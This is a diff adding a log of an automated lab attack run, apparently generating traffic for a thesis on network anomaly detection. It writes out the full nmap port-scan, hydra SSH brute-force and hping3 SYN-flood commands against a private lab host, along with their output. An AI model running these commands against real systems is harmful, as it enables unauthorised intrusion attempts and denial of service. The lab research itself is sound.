@@ -1,0 +1,55 @@
+==============================================================================
+victim8 auto attack | mode=attack-only | python=/Users/polaris/Documents/deepseek-harness/default-workspace/2027-thesis-network-anomaly/.venv/bin/python
+==============================================================================
+
+[attack-only] 不启动抓包/monitor，只向 victim8 发攻击。
+  SSH v8       192.168.64.17: OK
+  SSH attacker 192.168.64.3: OK
+计划（每个攻击在整分边界后 +2s 开始，避免跨窗污染）:
+  15:19:02  scan
+    ssh debian@192.168.64.3 sudo -n nmap -sT -Pn -n -p 1-1024 --max-retries 1 --scan-delay 8ms --host-timeout 55s 192.168.64.17 2>&1 | tail -8
+  15:20:02  bruteforce
+    ssh debian@192.168.64.3 printf 'wrongpass%d\n' $(seq 1 50) > /tmp/pwlist_lab.txt; timeout -k 5 40 sudo -n hydra -l demo -P /tmp/pwlist_lab.txt -t 8 -I -q ssh://192.168.64.17 2>&1 | tail -4
+  15:21:02  dos
+    ssh debian@192.168.64.3 timeout 45 sudo -n /usr/sbin/hping3 -S -p 80 -i u5000 -c 3000 192.168.64.17 2>&1 | tail -3
+
+等待 15:19:02 → scan ...
+[15:19:02] START scan
++ ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null ...
+[15:19:10] END   scan rc=0
+Nmap scan report for 192.168.64.17
+Host is up (0.00022s latency).
+Not shown: 1022 closed ports
+PORT   STATE SERVICE
+22/tcp open  ssh
+80/tcp open  http
+
+Nmap done: 1 IP address (1 host up) scanned in 8.26 seconds
+
+Warning: Permanently added '192.168.64.3' (ED25519) to the list of known hosts.
+
+
+等待 15:20:02 → bruteforce ...
+[15:20:02] START bruteforce
++ ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null ...
+[15:20:55] END   bruteforce rc=0
+[DATA] max 8 tasks per 1 server, overall 8 tasks, 50 login tries (l:1/p:50), ~7 tries per task
+[DATA] attacking ssh://192.168.64.17:22/
+1 of 1 target completed, 0 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-29 15:20:55
+
+Warning: Permanently added '192.168.64.3' (ED25519) to the list of known hosts.
+
+
+等待 15:21:02 → dos ...
+[15:21:02] START dos
++ ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null ...
+[15:21:18] END   dos rc=0
+len=44 ip=192.168.64.17 ttl=64 DF id=0 sport=80 flags=SA seq=2997 win=64240 rtt=6.2 ms
+len=44 ip=192.168.64.17 ttl=64 DF id=0 sport=80 flags=SA seq=2998 win=64240 rtt=0.6 ms
+len=44 ip=192.168.64.17 ttl=64 DF id=0 sport=80 flags=SA seq=2999 win=64240 rtt=3.8 ms
+
+Warning: Permanently added '192.168.64.3' (ED25519) to the list of known hosts.
+
+
+attack-only 完成。
